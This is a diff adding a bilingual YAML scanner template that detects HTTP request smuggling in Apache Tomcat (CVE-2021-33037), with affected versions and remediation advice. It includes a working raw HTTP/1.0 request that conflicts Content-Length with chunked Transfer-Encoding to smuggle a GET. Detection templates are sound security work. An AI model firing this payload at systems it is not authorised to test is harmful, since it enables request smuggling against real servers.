@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-go-2802
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /
+    Headers: ""
+    PostData: "POST / HTTP/1.0\r\nHost: {{Host}}\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\nConnection: keep-alive\r\n\r\n37\r\nGET /smug-{{randAlpha:8}} HTTP/1.0\r\nConnection: keep-alive\r\n\r\n\r\n0\r\n\r\n"
+    AdditionalParams: ""
+    Remark: 原始报文步骤：按字节直发，一次写入读回同一连接上的全部响应
+    ExecuteCondition: ""
+    Unsafe: true
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: 0
+    Target: body
+    Condition: match
+    Content: "HTTP/1\\.[01] \\d{3}[\\s\\S]*HTTP/1\\.[01] \\d{3}"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+PocNum: 1
+PocType: yaml
+References: https://owasp.org/www-community/attacks/Request_Smuggling
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-444
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - request-smuggling
+TagStatus: auto
+TagSource: manual
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: HTTP 请求走私 - HTTP/1.0 请求下忽略 Transfer-Encoding（Apache Tomcat CVE-2021-33037）
+    Description: |-
+      Apache Tomcat 10.0.0-M1~10.0.6、9.0.0.M1~9.0.46、8.5.0~8.5.66 存在 HTTP 请求走私漏洞（CVE-2021-33037）：
+      当请求行是 HTTP/1.0 时，Tomcat 会忽略 Transfer-Encoding 头、只按 Content-Length 读取请求体。
+      本模版以 HTTP/1.0 发送同时带 Content-Length: 4 与 Transfer-Encoding: chunked 的请求，分块体的数据段是一个完整的 GET 请求：
+      受影响版本只读 4 字节，把剩余的 GET 请求当作同一连接上的下一个请求处理，一次写入读回 2 个响应——即命中；已修复版本以分块编码读完整个请求体（1 个响应）。
+      Tomcat 位于按 TE 解析的反向代理之后时可被用于走私请求。影响版本：Tomcat < 10.0.7 / 9.0.47 / 8.5.68。
+      【迁移来源】本模版由 Go 热加载 POC 迁移而来（2026-12-26）：检测逻辑改用 yaml 引擎实现，原始报文步骤按字节直发（Unsafe=true）。
+      [Provenance] Migrated from the Go hot-load POC batch (2026-12-26): detection logic now runs on the YAML engine, and the raw-packet step is sent byte-for-byte (Unsafe=true).
+    Solution: |-
+      按 RFC 7230 统一前端代理与后端服务器的报文边界解析：同时出现 Content-Length 与 Transfer-Encoding 时必须拒绝请求或以 Transfer-Encoding 为准；
+      升级受影响的组件（如 Tomcat 升级到 9.0.47 / 8.5.68 / 10.0.7 及以上）；前端代理拒绝不规范的 Transfer-Encoding 值；
+      前后端复用连接时关闭不必要的 keep-alive 或改用各自独立的连接池。
+    AffectedProducts: "Apache Tomcat < 10.0.7 / 9.0.47 / 8.5.68"
+  en:
+    Name: HTTP Request Smuggling - Transfer-Encoding ignored on HTTP/1.0 requests (Apache Tomcat CVE-2021-33037)
+    Description: |-
+      Apache Tomcat 10.0.0-M1 to 10.0.6, 9.0.0.M1 to 9.0.46 and 8.5.0 to 8.5.66 are vulnerable to HTTP request smuggling (CVE-2021-33037):
+      when the request line is HTTP/1.0 Tomcat ignores the Transfer-Encoding header and reads the body by Content-Length only.
+      This template sends an HTTP/1.0 request with both Content-Length: 4 and Transfer-Encoding: chunked whose chunk data is a complete GET request:
+      affected versions read only 4 bytes and treat the remaining GET request as the next request on the connection (2 responses to one write - a hit);
+      patched versions read the whole chunked body (1 response). Behind a proxy that honours Transfer-Encoding this enables request smuggling.
+      Affected: Tomcat < 10.0.7 / 9.0.47 / 8.5.68.
+    Solution: |-
+      Make the front-end proxy and the back-end server agree on message boundaries per RFC 7230: reject requests carrying both Content-Length and Transfer-Encoding,
+      or honour Transfer-Encoding only. Upgrade affected components (e.g. Tomcat 9.0.47 / 8.5.68 / 10.0.7 or later);
+      reject malformed Transfer-Encoding values at the proxy; avoid unnecessary keep-alive connection reuse between front and back ends.
+    AffectedProducts: "Apache Tomcat < 10.0.7 / 9.0.47 / 8.5.68"
